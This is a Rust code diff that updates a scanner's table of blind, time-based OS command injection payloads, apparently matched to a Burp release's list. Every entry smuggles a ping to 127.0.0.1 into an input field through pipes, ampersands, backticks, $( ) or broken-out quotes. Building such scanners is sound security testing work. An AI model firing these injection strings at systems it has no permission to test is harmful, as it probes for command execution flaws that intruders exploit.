@@ -26,16 +26,22 @@ const fn p(speed: ScanSpeed, meta: u8, template: &'static str) -> OsTimePayload 
     }
 }
 
+/// Burp 2026.11.3's list (#1446, `qa/burp-captures-2026-12-11/timing-spot-check/`
+/// `req2.jsonl`): against 2026.7 every Windows `ping -n` also gets `-w`
+/// with the same count, the first payload's Unix pings lose their
+/// backticks, and a sixth Normal-speed payload runs the ping in backticks.
+/// The Thorough entries were not observed (a Normal-speed run).
 pub static OS_PING: &[OsTimePayload] = &[
     p(
         F,
         17,
-        "|ping -n %% 127.0.0.1||`ping -c %% 127.0.0.1` #' |ping -n %% 127.0.0.1||`ping -c %% 127.0.0.1` #\\\" |ping -n %% 127.0.0.1",
+        "|ping -n %% -w %% 127.0.0.1||ping -c %% 127.0.0.1 #' |ping -n %% -w %% 127.0.0.1||ping -c %% 127.0.0.1 #\\\" |ping -n %% -w %% 127.0.0.1||ping -c %% 127.0.0.1",
     ),
     p(N, 1, "|ping -c %% 127.0.0.1||x"),
-    p(N, 2, "&ping -n %% 127.0.0.1&"),
+    p(N, 2, "&ping -n %% -w %% 127.0.0.1&"),
     p(N, 1, "'|ping -c %% 127.0.0.1 #"),
-    p(N, 1, "\"|ping -n %% 127.0.0.1 ||"),
+    p(N, 1, "\"|ping -n %% -w %% 127.0.0.1 ||"),
+    p(N, 16, "`ping -c %% 127.0.0.1`"),
     p(T, 2, "&ping -c %% 127.0.0.1&"),
     p(T, 8, "\nping -c %% 127.0.0.1\n"),
     p(T, 32, "$(ping -c %% 127.0.0.1)"),
